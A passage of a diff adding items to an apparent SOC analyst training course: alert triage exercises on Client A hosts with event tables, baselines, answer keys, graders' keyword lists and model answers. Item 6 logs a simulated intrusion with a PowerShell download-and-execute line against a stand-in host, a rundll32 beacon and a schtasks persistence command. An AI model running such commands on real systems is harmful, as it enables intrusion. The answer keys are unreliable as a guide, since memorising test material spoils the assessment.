+      "md": "**Client A (finance business unit) analyst notes, Tuesday 2026-08-04. Local time is UTC+03.**\n\n- **ReportAddin.** Contoso ReportAddin is the approved month-end reporting add-in. Finance workbooks call encoded PowerShell through it. The detection rule excludes it with `filter_known_addins`, which matches the install path `\\Program Files\\Contoso\\ReportAddin\\`.\n- **CHG-6130** (approved, owner H. Varga): ReportAddin 3.2 was rolled out to finance hosts on 2026-08-01. The new installer puts the add-in in `\\Program Files (x86)\\Contoso\\ReportAddin\\`. Its files are signed by Contoso Ltd.\n- **Encoded PowerShell from any other location** is not approved by Client A.\n- **fin-fs-01.** Object-access auditing is not switched on for the share `\\\\fin-fs-01\\shared\\tools`.\n- **refresh.bat.** A finance team script on that share that refreshes workbook data. Client IT knows it is used in working hours. It has no change record and nobody has reviewed what is in it.\n- **Sysmon.** The agent on some finance workstations has been unreliable since the 2026-08-02 update.\n- **Budgets.** Follow the loop: 60 s, 2 min, 2 min, 3 min, 60 s, 3 min, 60 s."
+     }
+    ],
+    "opt": [
+     "The path in this alert was first seen only four days ago, so it is new and rare at Client A and should be treated as hostile",
+     "It is common across finance and moved to a new add-in path on 1 August, so it points at a business process the rule has not caught up with",
+     "79 hosts do it, so the activity is normal, the rule's logic is wrong and the alert is a false positive",
+     "The approved path went quiet on 31 July, so the add-in was removed and whatever runs now is using its name"
+    ],
+    "ans": 1,
+    "why": "41 hosts ran this behaviour under the old path to 31 July and 38 hosts have run it under the new path since 1 August, with nothing from any other location. That matches CHG-6130: the same add-in, moved. New is not rare: 38 hosts in four days is a rollout, not a one-off. The old path going quiet is the move itself, not a removal. And common does not make it a false positive: the activity happened as the rule describes, and adding the two rows together counts the same finance hosts twice.",
+    "how": {
+     "work": "At work, an L1 analyst does this on any alert that looks alarming on one host: counts how many hosts at that client do the same thing, because common and rare lead to different findings.",
+     "job": "Choose the statement that says what the 30-day baseline shows.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will choose one statement about what the 30-day baseline shows for the behaviour in the alert.\nA baseline answers a question about the whole client, not about one host.\nAt the end you can say whether the behaviour is normal here, and on what count."
+      },
+      {
+       "k": "where",
+       "x": "In the baseline table, each row is one place the behaviour was seen.\nRead every column of every row.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "The analyst notes hold what Client A has recorded about its own systems.\nRead them against the rows of the baseline.\nAsk of each bullet whether it bears on what the table counts.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "Read the three baselines in the order given.\nThe table you hold is a population baseline.",
+       "on": "reading:Step 3 · Contextualise, 2 minutes"
+      },
+      {
+       "k": "example",
+       "x": "Invented: at another client, a table counts a script host started by a scanner tool, by subnet.\nOne row reads: warehouse subnet, 15 hosts, first seen 2026-02-10, last seen 2026-03-09.\nRead as counts: 15 machines did it, and those two dates are the earliest and latest sightings in this table. It says nothing about before the first date."
+      },
+      {
+       "k": "you",
+       "x": "Read each row of the baseline on its own: how many hosts, from when, to when.\nThen hold each statement against the rows and the notes, one at a time.\nChoose the statement that the table and the notes support."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another client. Which statement does this 30-day baseline support?",
+      "data": {
+       "type": "text",
+       "title": "Mailer macro, Client B, 30 days",
+       "md": "```\nReports folder: 6 hosts\n  first seen 2026-08-03\n  last seen 2026-08-20\n  210 events\nAny other folder: 0 hosts\n```"
+      },
+      "opt": [
+       "Six hosts ran the macro from the reports folder, and one host ran it from another folder.",
+       "Two hundred and ten hosts ran the macro from the reports folder, and no host ran it from any other folder.",
+       "Six hosts ran the macro from the reports folder, and no host ran it from any other folder.",
+       "Six hosts ran the macro from the reports folder on 3 August only, and no host ran it from any other folder."
+      ],
+      "key": 2,
+      "yes": "The table counts six hosts in the reports folder and none elsewhere. Two hundred and ten is events, not hosts; one other host would contradict the zero; the dates run 3 to 20 August, not one day.",
+      "no": "Check each statement against the table: hosts, first and last dates, and events. Which one matches every number?"
+     }
+    }
+   },
+   {
+    "n": 4,
+    "kind": "verdict",
+    "pts": 13,
+    "t": "Loop steps 4 and 5 on ALR-3201. The command line is decoded for you. Choose the verdict, say whether you would escalate, and tick every ATT&CK technique the alert describes or the events show.",
+    "o": "ALR-3201 has a verdict, an escalation decision and its techniques, each tied to an event or a note.",
+    "help": {
+     "why": "Deciding comes after reconstruction. The verdict has to rest on what ran, what it touched and whether anyone approved it.",
+     "h1": "Read what the decoded command does, then ask who allowed it.",
+     "h3": "Walk the event table in time order: what started, what the command decoded to, what was written, whether anything left the host. Check the script's signer and path against the tenant notes. Then use the chapter's verdict table: did the described activity happen, and was it authorised. Tick techniques for what the command line shows, not for what the title fears."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 5 · Decide, 60 seconds",
+      "find": "the four-verdict table"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "each row's Time, Event, Image and Detail"
+     },
+     {
+      "k": "data",
+      "block": 4,
+      "find": "every bullet"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3201",
+       "title": "Office Application Spawning Encoded PowerShell",
+       "severity": "High",
+       "time": "2026-08-04T07:02:11Z",
+       "source": "EDR",
+       "host": "FIN-WS-0512",
+       "user": "r.haddad",
+       "tenant": "client-a",
+       "fields": {
+        "process": "powershell.exe (PID 9344)",
+        "parent": "EXCEL.EXE (PID 9120)",
+        "parent_command_line": "EXCEL.EXE /e /x \"C:\\Program Files (x86)\\Contoso\\ReportAddin\\Launch.xlam\"",
+        "command_line": "powershell.exe -nop -w hidden -enc JgAgACcAQwA6AFwAUAByAG8AZwByAGEAbQAgAEYA..."
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0512 Sysmon, Security and EDR events, 07:00-07:05Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "07:01:58",
+        "1 process",
+        "EXCEL.EXE (PID 9120)",
+        "parent explorer.exe (PID 5004); opens \\\\fin-fs-01\\reports\\Month-End-Consolidation.xlsm with the add-in Launch.xlam"
+       ],
+       [
+        "07:02:11",
+        "1 process",
+        "powershell.exe (PID 9344)",
+        "parent EXCEL.EXE (PID 9120); -nop -w hidden -enc JgAgACcAQwA6AFwAUAByAG8AZwByAGEAbQAgAEYAaQBsAGUAcwAgACgAeAA4ADYAKQBcAEMAbwBuAHQAbwBzAG8AXABSAGUAcABvAHIAdABBAGQAZABpAG4AXABlAHgAcABvAHIAdAAuAHAAcwAxACcAIAAtAFAAZQByAGkAbwBkACAAMgAwADIANgAtADAANwAgAC0ATwB1AHQAIAAnAFwAXABmAGkAbgAtAGYAcwAtADAAMQBcAHIAZQBwAG8AcgB0AHMAXABvAHUAdAAnAA=="
+       ],
+       [
+        "07:02:12",
+        "EDR file scan",
+        "export.ps1",
+        "C:\\Program Files (x86)\\Contoso\\ReportAddin\\export.ps1: Authenticode valid, signer Contoso Ltd"
+       ],
+       [
+        "07:02:14",
+        "11 file create",
+        "powershell.exe (PID 9344)",
+        "\\\\fin-fs-01\\reports\\out\\Consolidation-2026-07.csv"
+       ],
+       [
+        "07:02:30",
+        "4689 process end",
+        "powershell.exe (PID 9344)",
+        "exit status 0x0"
+       ],
+       [
+        "07:00:00 to 07:05:00",
+        "3 network (search result)",
+        "powershell.exe (PID 9344)",
+        "Sysmon search for network connections by PID 9344 in this window: no events"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Decoded -enc payload (decoded in a text tool, not run)",
+      "md": "`& 'C:\\Program Files (x86)\\Contoso\\ReportAddin\\export.ps1' -Period 2026-07 -Out '\\\\fin-fs-01\\reports\\out'`"
+     },
+     {
+      "type": "table",
+      "title": "Excel starting PowerShell with -enc or -w hidden, Client A, last 30 days, by add-in path in the parent command line",
+      "h": [
+       "Add-in path in parent command line",
+       "Hosts",
+       "First seen",
+       "Last seen",
+       "Events"
+      ],
+      "r": [
+       [
+        "\\Program Files\\Contoso\\ReportAddin\\",
+        "41",
+        "2026-07-05",
+        "2026-07-31",
+        "214"
+       ],
+       [
+        "\\Program Files (x86)\\Contoso\\ReportAddin\\",
+        "38",
+        "2026-08-01",
+        "2026-08-04",
+        "97"
+       ],
+       [
+        "Any other location",
+        "0",
+        "none",
+        "none",
+        "0"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Client A analyst notes",
+      "md": "**Client A (finance business unit) analyst notes, Tuesday 2026-08-04. Local time is UTC+03.**\n\n- **ReportAddin.** Contoso ReportAddin is the approved month-end reporting add-in. Finance workbooks call encoded PowerShell through it. The detection rule excludes it with `filter_known_addins`, which matches the install path `\\Program Files\\Contoso\\ReportAddin\\`.\n- **CHG-6130** (approved, owner H. Varga): ReportAddin 3.2 was rolled out to finance hosts on 2026-08-01. The new installer puts the add-in in `\\Program Files (x86)\\Contoso\\ReportAddin\\`. Its files are signed by Contoso Ltd.\n- **Encoded PowerShell from any other location** is not approved by Client A.\n- **fin-fs-01.** Object-access auditing is not switched on for the share `\\\\fin-fs-01\\shared\\tools`.\n- **refresh.bat.** A finance team script on that share that refreshes workbook data. Client IT knows it is used in working hours. It has no change record and nobody has reviewed what is in it.\n- **Sysmon.** The agent on some finance workstations has been unreliable since the 2026-08-02 update.\n- **Budgets.** Follow the loop: 60 s, 2 min, 2 min, 3 min, 60 s, 3 min, 60 s."
+     }
+    ],
+    "tech_opt": [
+     "T1059.001 PowerShell",
+     "T1027 Obfuscated Files or Information",
+     "T1204.002 Malicious File",
+     "T1566.001 Spearphishing Attachment",
+     "T1547.001 Registry Run Keys / Startup Folder",
+     "T1071.001 Web Protocols"
+    ],
+    "ans": {
+     "verdict": "BTP",
+     "escalate": false,
+     "techniques": [
+      "T1059.001",
+      "T1027"
+     ]
+    },
+    "why": "Excel started a hidden, encoded PowerShell as the rule says, so it was right to fire. The parent command line, the signed export.ps1 under the new add-in path and the decoded report export all match the approved change CHG-6130, and nothing else ran. That is a benign true positive. It would change if the script were unsigned, the path were outside both add-in folders, or the process reached out to the network. It is not a false positive: the rule's logic was right and the activity happened; only the filter has not caught up with the change. No file arrived by mail, no Run key was written and nothing left the host, so the other four techniques stay unticked.",
+    "how": {
+     "work": "At work, an L1 analyst does this on every alert that fires on a known business tool: proves from the events that it is the tool, and from a record that somebody approved it.",
+     "job": "Record a verdict, an escalation decision and the techniques the alert describes or the events show.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will rebuild what happened from the events, then decide: a verdict, whether to escalate, and the techniques.\nThe command line is decoded for you, so you read it as text and never run it.\nAt the end each technique and each part of the verdict is tied to a row or a note."
+      },
+      {
+       "k": "where",
+       "x": "In the events table, read the rows in time order, and for each one the `Image` and the `Detail`.\nNote what started what and what each row touched.\nRead every `Detail` to the end of its line.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "In the analyst notes, read every bullet.\nSay what each one bears on, and which rows it is about.",
+       "on": "data:4"
+      },
+      {
+       "k": "where",
+       "x": "Read the table of four verdicts.\nIt gives the exact words to use, and what each one means.",
+       "on": "reading:Step 5 · Decide, 60 seconds"
+      },
+      {
+       "k": "example",
+       "x": "Invented: another client's alert, msiexec.exe running a file from a user's Downloads folder.\nReconstruct: who started it, what it wrote, where it connected.\nDecide: use the table's own words, say how sure you are, and name the one fact that would change your mind."
+      },
+      {
+       "k": "you",
+       "x": "Reconstruct first: list the rows in time order and say what each one adds.\nThen check each against the client's notes and the baseline.\nAnswer two questions: did the activity the rule describes happen, and does any record approve it? That pair picks the verdict, in the table's words.\nTick a technique only when you can name the row or the note that shows it."
+      },
+      {
+       "k": "check",
+       "x": "The verdict is worth half the step, the escalation decision a fifth and the techniques the rest. A missing technique and an extra one both lower the technique share. The step counts as right when the verdict and the escalation decision are both right."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: at 03:12 UTC the payroll clerk's account approved a payment to a new bank account, from a laptop that account has never used. The clerk, reached by phone, says they were asleep and approved nothing. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "P-702",
+        "title": "Payment approved from an unknown laptop",
+        "severity": "High",
+        "time": "2026-09-14T03:12:00Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "TP",
+       "escalate": true
+      },
+      "yes": "The approval really happened, from a device this account has never used, and the person who owns the account says it was not them. Real and unauthorised: it goes up.",
+      "no": "Ask two questions: did the approval happen, and does the account's owner say it was theirs? Compare the laptop and the owner's account of events with what is normal."
+     }
+    }
+   },
+   {
+    "n": 5,
+    "kind": "write",
+    "pts": 10,
+    "min_words": 50,
+    "t": "Loop step 7 for ALR-3201. Write the tuning recommendation for the detection engineer: what fired, why it was right to fire and which change record approves the activity, what you propose for the rule's filter and which folder it adds, how the rule would still catch a stranger's script dropped in that folder, and what your proposal would have missed in the history.",
+    "o": "The detection engineer has a note that says which rule fired, why that was correct, one proposed change with its safeguard, and the cost of that change over past data.",
+    "help": {
+     "why": "A tuning suggestion nobody tested is how detection coverage quietly dies. The engineer needs the proposal and its price together.",
+     "h1": "The step instruction lists four parts. Give each one a sentence.",
+     "h3": "Name the rule and the host. Say why the activity was approved, quoting the record. Propose the narrowest change that would stop this alert, and think about how an attacker could hide behind it. Then use the baseline table to say how many past events your change would have silenced and whether any of them mattered."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 7 · Hand off, 60 seconds",
+      "find": "the paragraph on tuning recommendations"
+     },
+     {
+      "k": "read",
+      "sec": "The detection corner",
+      "find": "the rule and the three notes under it"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "every row and column"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3201",
+       "title": "Office Application Spawning Encoded PowerShell",
+       "severity": "High",
+       "time": "2026-08-04T07:02:11Z",
+       "source": "EDR",
+       "host": "FIN-WS-0512",
+       "user": "r.haddad",
+       "tenant": "client-a",
+       "fields": {
+        "process": "powershell.exe (PID 9344)",
+        "parent": "EXCEL.EXE (PID 9120)",
+        "parent_command_line": "EXCEL.EXE /e /x \"C:\\Program Files (x86)\\Contoso\\ReportAddin\\Launch.xlam\"",
+        "command_line": "powershell.exe -nop -w hidden -enc JgAgACcAQwA6AFwAUAByAG8AZwByAGEAbQAgAEYA..."
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0512 Sysmon, Security and EDR events, 07:00-07:05Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "07:01:58",
+        "1 process",
+        "EXCEL.EXE (PID 9120)",
+        "parent explorer.exe (PID 5004); opens \\\\fin-fs-01\\reports\\Month-End-Consolidation.xlsm with the add-in Launch.xlam"
+       ],
+       [
+        "07:02:11",
+        "1 process",
+        "powershell.exe (PID 9344)",
+        "parent EXCEL.EXE (PID 9120); -nop -w hidden -enc JgAgACcAQwA6AFwAUAByAG8AZwByAGEAbQAgAEYAaQBsAGUAcwAgACgAeAA4ADYAKQBcAEMAbwBuAHQAbwBzAG8AXABSAGUAcABvAHIAdABBAGQAZABpAG4AXABlAHgAcABvAHIAdAAuAHAAcwAxACcAIAAtAFAAZQByAGkAbwBkACAAMgAwADIANgAtADAANwAgAC0ATwB1AHQAIAAnAFwAXABmAGkAbgAtAGYAcwAtADAAMQBcAHIAZQBwAG8AcgB0AHMAXABvAHUAdAAnAA=="
+       ],
+       [
+        "07:02:12",
+        "EDR file scan",
+        "export.ps1",
+        "C:\\Program Files (x86)\\Contoso\\ReportAddin\\export.ps1: Authenticode valid, signer Contoso Ltd"
+       ],
+       [
+        "07:02:14",
+        "11 file create",
+        "powershell.exe (PID 9344)",
+        "\\\\fin-fs-01\\reports\\out\\Consolidation-2026-07.csv"
+       ],
+       [
+        "07:02:30",
+        "4689 process end",
+        "powershell.exe (PID 9344)",
+        "exit status 0x0; no network connection made by this process"
+       ]
+      ]
+     },
+     {
+      "type": "table",
+      "title": "Excel starting PowerShell with -enc or -w hidden, Client A, last 30 days, by add-in path in the parent command line",
+      "h": [
+       "Add-in path in parent command line",
+       "Hosts",
+       "First seen",
+       "Last seen",
+       "Events"
+      ],
+      "r": [
+       [
+        "\\Program Files\\Contoso\\ReportAddin\\",
+        "41",
+        "2026-07-05",
+        "2026-07-31",
+        "214"
+       ],
+       [
+        "\\Program Files (x86)\\Contoso\\ReportAddin\\",
+        "38",
+        "2026-08-01",
+        "2026-08-04",
+        "97"
+       ],
+       [
+        "Any other location",
+        "0",
+        "none",
+        "none",
+        "0"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Client A analyst notes",
+      "md": "**Client A (finance business unit) analyst notes, Tuesday 2026-08-04. Local time is UTC+03.**\n\n- **ReportAddin.** Contoso ReportAddin is the approved month-end reporting add-in. Finance workbooks call encoded PowerShell through it. The detection rule excludes it with `filter_known_addins`, which matches the install path `\\Program Files\\Contoso\\ReportAddin\\`.\n- **CHG-6130** (approved, owner H. Varga): ReportAddin 3.2 was rolled out to finance hosts on 2026-08-01. The new installer puts the add-in in `\\Program Files (x86)\\Contoso\\ReportAddin\\`. Its files are signed by Contoso Ltd.\n- **Encoded PowerShell from any other location** is not approved by Client A.\n- **fin-fs-01.** Object-access auditing is not switched on for the share `\\\\fin-fs-01\\shared\\tools`.\n- **refresh.bat.** A finance team script on that share that refreshes workbook data. Client IT knows it is used in working hours. It has no change record and nobody has reviewed what is in it.\n- **Sysmon.** The agent on some finance workstations has been unreliable since the 2026-08-02 update.\n- **Budgets.** Follow the loop: 60 s, 2 min, 2 min, 3 min, 60 s, 3 min, 60 s."
+     }
+    ],
+    "must": [
+     [
+      "filter_known_addins",
+      "filter",
+      "exclu",
+      "allowlist",
+      "allow list",
+      "whitelist"
+     ],
+     [
+      "x86",
+      "Program Files (x86)"
+     ],
+     [
+      "CHG-6130",
+      "CHG6130",
+      "CHG 6130"
+     ],
+     [
+      "signed",
+      "signature",
+      "signer",
+      "sign",
+      "publisher",
+      "hash",
+      "authenticode",
+      "certificate",
+      "cert"
+     ],
+     [
+      "would miss",
+      "miss",
+      "historical",
+      "history",
+      "false negative",
+      "suppress",
+      "silenc",
+      "hide",
+      "hidden",
+      "97",
+      "past"
+     ]
+    ],
+    "model": "Rule: Office Application Spawning Encoded PowerShell fired on FIN-WS-0512 at 07:02Z. It was right to fire: Excel ran encoded PowerShell, but under approved change CHG-6130, which moved the ReportAddin install path to Program Files (x86). Proposal: extend filter_known_addins to also match \\Program Files (x86)\\Contoso\\ReportAddin\\ and require that the script is signed by Contoso Ltd, not the path alone. What it would miss: a path-only filter would hide an attacker who drops a script into that folder, so the signer check matters; against the last 30 days the 97 events under the new path would all have been suppressed and none was malicious.",
+    "how": {
+     "work": "At work, an L1 analyst does this after closing an alert on approved activity: tells the detection engineer what to change in the rule and what that change would cost, so the same alert stops eating time.",
+     "job": "Write the tuning recommendation for the detection engineer, in a form a reviewer could act on.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will write the Hand off note for the detection engineer: a tuning recommendation for the rule that fired.\nThe engineer was not in the alert and has to be able to act on your note alone.\nAt the end it says which rule fired, why that was right, one change with its safeguard, and its cost."
+      },
+      {
+       "k": "where",
+       "x": "Read the paragraph on tuning recommendations.\nIt lists the parts a recommendation must carry, in order.\nUse that order for your note.",
+       "on": "reading:Step 7 · Hand off, 60 seconds"
+      },
+      {
+       "k": "where",
+       "x": "Read the Sigma rule and the three notes under it.\nThey are about how a good rule is built, so you can see what you would be changing.",
+       "on": "reading:The detection corner"
+      },
+      {
+       "k": "where",
+       "x": "In the analyst notes, read every bullet and mark the ones that bear on this rule.\nCopy any name or number you use exactly as the bullet writes it.",
+       "on": "data:3"
+      },
+      {
+       "k": "example",
+       "x": "Invented layout for any tuning note: the rule and why it was right to fire, then the approving change, then your one proposal, then the cost over old events.\nEach part is one or two sentences and holds a fact or a number a reviewer can check.\nThe order is the layout; the content comes from your own alert."
+      },
+      {
+       "k": "you",
+       "x": "Take the step's parts in the order it gives them and write one or two sentences for each.\nSay exactly what you would allow, and say what must still alert.\nGive a number from the baseline for the cost, and say whether it matters."
+      },
+      {
+       "k": "check",
+       "x": "The check reads your note for the parts the step asks for, and needs 50 words or more. It does not judge how well you argue, so compare yours with the model answer afterwards."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on another rule. It fires about 400 times a month on one finance tool, ExportTool.exe. The 3 real attacks seen this month all hit finance hosts and came as bursts of 8 to 12 events an hour. Which proposal could the engineer apply as written and still catch those bursts?",
+      "opt": [
+       "Skip the rule only for the ExportTool.exe whose checksum matches the vendor's release and that starts from its own folder D:\\Tools\\Export\\, and keep alerting on every other process.",
+       "Raise the rule's threshold from 5 events an hour to 50 on every finance host, so the finance tool no longer reaches it while the rule stays switched on.",
+       "Switch the rule off on every finance host that runs ExportTool.exe, because that is where the noise comes from and the tool's vendor stands behind it."
+      ],
+      "key": 0,
+      "yes": "Only the vendor's exact ExportTool.exe, by checksum and folder, is skipped, so a burst from any other process, or a swapped copy, still reaches the engineer. A threshold of 50 or the rule off on those hosts would stop the 3 real attacks too.",
+      "no": "The proposal has to stop the noise and still catch bursts of 8 to 12 events an hour on finance hosts. Which one does both?"
+     }
+    }
+   },
+   {
+    "n": 6,
+    "kind": "query",
+    "pts": 7,
+    "t": "Loop step 4, Reconstruct, on ALR-3202. The verdict is clear early, but the response depends on what came after. The table holds everything Sysmon recorded on the host in twenty minutes. Type a search that returns the one event that shows persistence and no other row, and run it.",
+    "o": "Done when: your search returns the event that shows persistence, and only that event.",
+    "help": {
+     "why": "The verdict ends the question, but scope decides the response. Persistence is what tells you whether a reimage is enough, and on a busy host you find it by searching, not by scrolling.",
+     "h1": "Keep reading after the point where you are already sure. Persistence is something set to run again later.",
+     "h3": "Use the chapter's narrative shape: delivery, execution, persistence, network, impact. Search for the kind of row that could set something to run again, and read what comes back. If more than one row comes back, read the Detail of each and add a term that keeps the one that sets something up and drops the ones that only look."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Step 4 · Reconstruct, 3 minutes",
+      "find": "the list of five things and the failure mode that follows it"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "the Image and Detail columns"
+     }
+    ],
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "ALR-3202",
+       "title": "Mshta Executing Remote Content",
+       "severity": "High",
+       "time": "2026-08-04T01:47:22Z",
+       "source": "EDR",
+       "host": "FIN-WS-0391",
+       "user": "m.reyes",
+       "tenant": "client-a",
+       "fields": {
+        "process": "mshta.exe (PID 7188)",
+        "parent": "explorer.exe (PID 4210)",
+        "command_line": "mshta.exe hxxps://docs-share[.]example/view.hta"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "FIN-WS-0391 (10.20.3.91) Sysmon events, every process, 01:30-01:50Z",
+      "h": [
+       "Time",
+       "Event",
+       "Image",
+       "Detail"
+      ],
+      "r": [
+       [
+        "01:30:12",
+        "22 DNS",
+        "svchost.exe (PID 1320)",
+        "wsus.client-a.example resolves to 10.20.0.40"
+       ],
+       [
+        "01:30:13",
+        "3 network",
+        "svchost.exe (PID 1320)",
+        "10.20.3.91:49701 to 10.20.0.40:8530"
+       ],
+       [
+        "01:31:40",
+        "1 process",
+        "taskhostw.exe (PID 6012)",
+        "parent svchost.exe (PID 1320); taskhostw.exe Install $(Arg0)"
+       ],
+       [
+        "01:32:05",
+        "11 file create",
+        "MsMpEng.exe (PID 3120)",
+        "C:\\ProgramData\\Microsoft\\Windows Defender\\Scans\\mpcache-7A1.bin"
+       ],
+       [
+        "01:33:18",
+        "1 process",
+        "invagent.exe (PID 6120)",
+        "parent services.exe (PID 780); \"C:\\Program Files\\AssetInventory\\invagent.exe\" --hourly"
+       ],
+       [
+        "01:33:20",
+        "1 process",
+        "schtasks.exe (PID 6188)",
+        "parent invagent.exe (PID 6120); schtasks /query /fo csv /v"
+       ],
+       [
+        "01:33:22",
+        "1 process",
+        "reg.exe (PID 6204)",
+        "parent invagent.exe (PID 6120); reg query HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run"
+       ],
+       [
+        "01:33:24",
+        "3 network",
+        "invagent.exe (PID 6120)",
+        "10.20.3.91:49709 to 10.20.0.25:8443"
+       ],
+       [
+        "01:35:02",
+        "22 DNS",
+        "OneDrive.exe (PID 4388)",
+        "client-a-my.sharepoint.example resolves to 203.0.113.41"
+       ],
+       [
+        "01:35:03",
+        "3 network",
+        "OneDrive.exe (PID 4388)",
+        "10.20.3.91:49714 to 203.0.113.41:443"
+       ],
+       [
+        "01:36:47",
+        "11 file create",
+        "OneDrive.exe (PID 4388)",
+        "C:\\Users\\m.reyes\\OneDrive - Client A\\Budget\\Q3-forecast.xlsx"
+       ],
+       [
+        "01:38:15",
+        "1 process",
+        "msedge.exe (PID 5902)",
+        "parent explorer.exe (PID 4210); \"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe\""
+       ],
+       [
+        "01:38:17",
+        "22 DNS",
+        "msedge.exe (PID 5902)",
+        "mail.client-a.example resolves to 203.0.113.60"
+       ],
+       [
+        "01:38:18",
+        "3 network",
+        "msedge.exe (PID 5902)",
+        "10.20.3.91:49722 to 203.0.113.60:443"
+       ],
+       [
+        "01:40:09",
+        "11 file create",
+        "msedge.exe (PID 5902)",
+        "C:\\Users\\m.reyes\\AppData\\Local\\Microsoft\\Edge\\User Data\\Default\\Cache\\f_00a41c"
+       ],
+       [
+        "01:41:30",
+        "3 network",
+        "svchost.exe (PID 1320)",
+        "10.20.3.91:49727 to 10.20.0.40:8530"
+       ],
+       [
+        "01:42:55",
+        "1 process",
+        "SearchProtocolHost.exe (PID 6390)",
+        "parent SearchIndexer.exe (PID 5120); SearchProtocolHost.exe Global\\UsGthrFltPipeMssGthrPipe12_"
+       ],
+       [
+        "01:44:02",
+        "11 file create",
+        "MsMpEng.exe (PID 3120)",
+        "C:\\ProgramData\\Microsoft\\Windows Defender\\Scans\\mpcache-7A2.bin"
+       ],
+       [
+        "01:45:36",
+        "3 network",
+        "msedge.exe (PID 5902)",
+        "10.20.3.91:49790 to 203.0.113.60:443"
+       ],
+       [
+        "01:46:58",
+        "11 file create",
+        "msedge.exe (PID 5902)",
+        "C:\\Users\\m.reyes\\Downloads\\Remittance-Aug.lnk"
+       ],
+       [
+        "01:47:05",
+        "3 network",
+        "OneDrive.exe (PID 4388)",
+        "10.20.3.91:49805 to 203.0.113.41:443"
+       ],
+       [
+        "01:47:22",
+        "1 process",
+        "mshta.exe (PID 7188)",
+        "parent explorer.exe (PID 4210); mshta.exe hxxps://docs-share[.]example/view.hta"
+       ],
+       [
+        "01:47:25",
+        "22 DNS",
+        "mshta.exe (PID 7188)",
+        "docs-share[.]example resolves to 198.51.100.77"
+       ],
+       [
+        "01:47:26",
+        "3 network",
+        "mshta.exe (PID 7188)",
+        "10.20.3.91:49812 to 198.51.100.77:443"
+       ],
+       [
+        "01:47:31",
+        "1 process",
+        "powershell.exe (PID 7340)",
+        "parent mshta.exe (PID 7188); -nop -w hidden -c \"IEX ((New-Object Net.WebClient).DownloadString('hxxps://docs-share[.]example/s.ps1'))\""
+       ],
+       [
+        "01:47:38",
+        "22 DNS",
+        "svchost.exe (PID 1320)",
+        "wsus.client-a.example resolves to 10.20.0.40"
+       ],
+       [
+        "01:47:44",
+        "11 file create",
+        "powershell.exe (PID 7340)",
+        "C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll"
+       ],
+       [
+        "01:47:52",
+        "1 process",
+        "rundll32.exe (PID 7410)",
+        "parent powershell.exe (PID 7340); rundll32.exe C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll,Start"
+       ],
+       [
+        "01:48:01",
+        "11 file create",
+        "MsMpEng.exe (PID 3120)",
+        "C:\\ProgramData\\Microsoft\\Windows Defender\\Scans\\mpcache-7A3.bin"
+       ],
+       [
+        "01:48:10",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49830 to 198.51.100.77:8443"
+       ],
+       [
+        "01:48:20",
+        "1 process",
+        "schtasks.exe (PID 7466)",
+        "parent powershell.exe (PID 7340); schtasks /create /tn \"SyncHelper\" /tr \"rundll32.exe C:\\Users\\m.reyes\\AppData\\Local\\Temp\\sync.dll,Start\" /sc minute /mo 30"
+       ],
+       [
+        "01:48:22",
+        "1 process",
+        "conhost.exe (PID 7480)",
+        "parent schtasks.exe (PID 7466); \\??\\C:\\Windows\\system32\\conhost.exe 0xffffffff -ForceV1"
+       ],
+       [
+        "01:48:40",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49836 to 198.51.100.77:8443"
+       ],
+       [
+        "01:48:55",
+        "3 network",
+        "msedge.exe (PID 5902)",
+        "10.20.3.91:49842 to 203.0.113.60:443"
+       ],
+       [
+        "01:49:10",
+        "3 network",
+        "rundll32.exe (PID 7410)",
+        "10.20.3.91:49851 to 198.51.100.77:8443"
+       ],
+       [
+        "01:49:31",
+        "22 DNS",
+        "OneDrive.exe (PID 4388)",
+        "client-a-my.sharepoint.example resolves to 203.0.113.41"
+       ]
+      ]
+     }
+    ],
+    "ans": [
+     30
+    ],
+    "model": "Image:schtasks* AND Detail:*/create*",
